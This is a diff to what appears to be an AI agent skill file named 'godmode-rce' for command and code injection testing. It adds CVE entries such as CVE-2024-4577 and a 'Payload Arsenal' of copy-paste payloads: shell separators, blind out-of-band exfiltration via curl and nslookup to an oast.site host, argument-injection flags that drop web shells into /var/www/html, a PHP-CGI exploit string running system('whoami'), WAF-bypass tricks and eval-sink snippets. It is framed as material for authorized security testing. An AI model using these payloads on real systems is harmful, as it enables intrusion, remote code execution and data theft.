@@ -1,7 +1,7 @@
 ---
 name: godmode-rce
 description: "Remote code / command execution for authorized web and API testing: detect and exploit OS command injection (in-band, blind, time-based), argument/option injection (CWE-88), and code injection in eval-family sinks (PHP, Python, Node, Ruby, Java, Perl). Covers input-to-shell discovery, separator/metacharacter payloads, blind confirmation via timing and OAST, filter/WAF bypass (quoting, variable expansion, IFS, wildcards, base64/encoding), argument-injection flag abuse when separators are filtered, deserialization and SSTI/SQLi→RCE chaining, and safe reverse-shell/PoC handling. Load when user input may reach a shell, interpreter, or dangerous API — ping/host/convert/export features, file processors, webhooks, or when chaining another bug (SQLi/SSTI/SSRF/XXE/upload) to code execution."
-version: "1.0.0"
+version: "1.1.0"
 last_verified: "2026-12-25"
 category: web
 surface: "Web application / API / Host OS"
@@ -83,6 +83,21 @@ sources:
     kind: tool
   - title: "HackTricks — Command Injection"
     url: "https://book.hacktricks.xyz/pentesting-web/command-injection"
+    kind: research
+  - title: "DEVCORE — CVE-2024-4577: PHP-CGI argument injection RCE (Best-Fit encoding)"
+    url: "https://devco.re/blog/2024/06/06/security-alert-cve-2024-4577-php-cgi-argument-injection-vulnerability-en/"
+    date: "2024-06"
+    kind: advisory
+  - title: "NVD — CVE-2024-4577 (PHP-CGI argument injection)"
+    url: "https://nvd.nist.gov/vuln/detail/CVE-2024-4577"
+    date: "2024-06"
+    kind: cve
+  - title: "Sonar — argument-injection-vectors (curated exploitable-option list)"
+    url: "https://sonarsource.github.io/argument-injection-vectors/"
+    kind: research
+  - title: "Sonar — Securing Developer Tools: Unpatched Code Vulnerabilities in Gogs (CVE-2024-39930/39932, argument injection)"
+    url: "https://www.sonarsource.com/blog/securing-developer-tools-unpatched-code-vulnerabilities-in-gogs-1/"
+    date: "2024-07"
     kind: research
 ---
 
@@ -270,17 +285,48 @@ Keep dated and sourced; verify numbers/versions against NVD or the vendor before
 
 | Date | Technique / CVE | Applies to | Notes / Source |
 |---|---|---|---|
+| 2024-06 | **CVE-2024-4577 — PHP-CGI argument injection → RCE** | PHP-CGI on **Windows** (Apache + PHP-CGI, XAMPP default); fixed 8.1.29 / 8.2.20 / 8.3.8 | Patch-bypass of CVE-2012-1823 via Windows **Best-Fit** encoding: a soft-hyphen (`%AD`) is folded to `-`, injecting `php.ini`-overriding flags (`-d allow_url_include=1 -d auto_prepend_file=php://input`) → run POST-body PHP. CVSS ~9.8, actively exploited — DEVCORE (Orange Tsai) / NVD |
+| 2024-07 | **CVE-2024-39930 / CVE-2024-39932 — argument injection → RCE** | Gogs built-in SSH server; changes-preview feature | CVSS 9.9; inject `--` flags into the invoked binary; mirrors the Git/Mercurial `--upload-pack`/`--config` class — Sonar |
+| 2025 | **CVE-2025-43730 — argument injection (CWE-88)** | Dell ThinOS 10 < 2508_10.0127 | Improper neutralization of argument delimiters → OS command exec — NVD |
+| 2025 | **CVE-2025-44880 — pre-auth OS command injection** | DrayTek VigorSwitch (CGI endpoint) | Unauthenticated RCE via a CGI parameter reaching a shell — NVD |
 | 2024 | **CVE-2024-0815 — command injection via download helper (filter bypass)** | PaddlePaddle `paddle.utils.download._wget_download` 2.6.0 | Filter on the URL/args bypassed to inject into `wget` — NVD |
 | 2025 | **CVE-2025-47901 — blind OS command injection** | Microchip Time Provider 4100 | Authenticated input reaches a shell; no output (blind) — NVD |
-| ongoing | **Argument injection (CWE-88) as separator-filter bypass** | apps using exec arrays + `curl`/`git`/`tar`/`wget` | Inject `-`/`--` flags to repurpose the invoked binary — PayloadsAllTheThings / OWASP |
-| ongoing | **Deserialization → RCE gadget chains** | Java (ysoserial), PHP (phpggc), Python pickle | Primary modern RCE route in many stacks — tool docs |
+| ongoing | **Argument injection (CWE-88) as separator-filter bypass** | apps using exec arrays + `curl`/`git`/`tar`/`wget`/`rsync`/`ssh` | Inject `-`/`--` flags to repurpose the invoked binary — Sonar argument-injection-vectors / PayloadsAllTheThings / OWASP |
+| ongoing | **`child_process` `shell:true` allowlist bypass** | Node.js apps that allowlist the command name but join args with `shell:true` | Shell metacharacters survive in the argument string → classic injection despite the allowlist — GHSA/Snyk |
+| ongoing | **Deserialization → RCE gadget chains** | Java (ysoserial), PHP (phpggc), Python pickle | Primary modern RCE route in many stacks — `godmode-deserialization` |
 | ongoing | **SSTI / SQLi / SSRF→Redis chains to RCE** | template engines, MSSQL/PgSQL, internal Redis | See the related godmode skills — PortSwigger / research |
 
 Never invent CVE numbers; if unsure, cite the technique and the advisory.
 
 ---
 
+## Payload Arsenal
+
+The payloads above cover the common path. The **full, copy-paste arsenal** — all separator/metacharacter variants (Unix + Windows + PowerShell), blind time/OAST confirmations, per-language code-injection sinks (PHP, Python, Node, Ruby, Perl, Java EL/OGNL/SpEL), the **argument-injection flag catalogue** (`curl`/`wget`/`git`/`tar`/`rsync`/`ssh`/`zip`/`find`/`ffmpeg`/`gcc`/`java`), CVE-2024-4577-style PHP-CGI flag injection, GTFOBins escapes, and safe reverse-shell/upgrade snippets — is in [`arsenal.md`](arsenal.md) in this skill folder. Load it for the exhaustive per-sink set.
+
+High-signal selection:
+
+```bash
+# Unix separators / substitution (append to a shelled-out value)
+;id    |id    ||id    &&id    `id`    $(id)    %0aid    %0d%0aid    $(printf id)
+# blind confirm: timing, then OAST (DNS even when only DNS egress)
+;sleep 10;    &nslookup $(whoami).<id>.oast.site&    ;curl http://<id>.oast.site/$(id|base64)|
+# argument injection when separators are filtered (value starts with -)
+curl:  -o/var/www/html/s.php http://<id>/s   | tar: --checkpoint=1 --checkpoint-action=exec=id
+git:   -c core.fsmonitor=id   | wget: -O/var/www/html/x.php http://<id>/x  | ssh: -oProxyCommand=id
+# PHP-CGI Best-Fit flag injection (CVE-2024-4577, Windows) — query string
+?%ADd+allow_url_include%3D1+%ADd+auto_prepend_file%3Dphp://input   (POST body = <?php system('whoami');?>)
+```
+```python
+__import__('os').popen('id').read()                 # Python eval/exec
+```
+```javascript
+require('child_process').execSync('id').toString()  # Node Function/vm
+```
+
 ## WAF / Filter / Defense Bypass
+
+Each bypass is tied to the defense it defeats; the **full Bypass Playbook** — whitespace/`$IFS`, separator swaps, keyword splitting/quoting/globbing, base64/hex/env-var reconstruction, Windows `^`/substring, PowerShell encoding, and the argument-injection pivot with its flag catalogue — is in [`bypasses.md`](bypasses.md).
 
 ```bash
 # blocked spaces -> ${IFS} / tab / brace expansion
@@ -296,7 +342,7 @@ a=/etc/passwd; cat $a       ${PATH:0:1} -> "/"
 who^ami       w"h"oami      %HOMEPATH:~0,1%
 ```
 
-Match the bypass to the exact filter and shell observed. When separators are truly gone, switch to **argument injection** (above). Full set in `godmode-waf-bypass`.
+Match the bypass to the exact filter and shell observed. When separators are truly gone, switch to **argument injection** (above). Cross-surface WAF evasion lives in `godmode-waf-bypass`.
 
 ---
 
@@ -357,5 +403,8 @@ commix --url='https://target/?host=FUZZ' --level=2
 - PayloadsAllTheThings — Command Injection and Argument Injection — https://github.com/swisskyrepo/PayloadsAllTheThings
 - commix — automated exploitation — https://github.com/commixproject/commix
 - GTFOBins — binary-to-shell escapes — https://gtfobins.github.io/
-- CVEs — CVE-2024-0815 (filter-bypass cmd injection), CVE-2025-47901 (blind cmd injection) — see NVD
+- CVEs — CVE-2024-4577 (PHP-CGI argument injection RCE), CVE-2024-39930/39932 (Gogs argument injection), CVE-2024-0815 (filter-bypass cmd injection), CVE-2025-47901 (blind cmd injection), CVE-2025-43730 (Dell ThinOS arg injection), CVE-2025-44880 (DrayTek pre-auth RCE) — see NVD / vendor advisories
+- DEVCORE — CVE-2024-4577 PHP-CGI argument injection — https://devco.re/blog/2024/06/06/security-alert-cve-2024-4577-php-cgi-argument-injection-vulnerability-en/
+- Sonar — argument-injection-vectors (exploitable-option catalogue) — https://sonarsource.github.io/argument-injection-vectors/
 - HackTricks — Command Injection — https://book.hacktricks.xyz/pentesting-web/command-injection
+- Companion files in this folder: [`arsenal.md`](arsenal.md), [`bypasses.md`](bypasses.md)
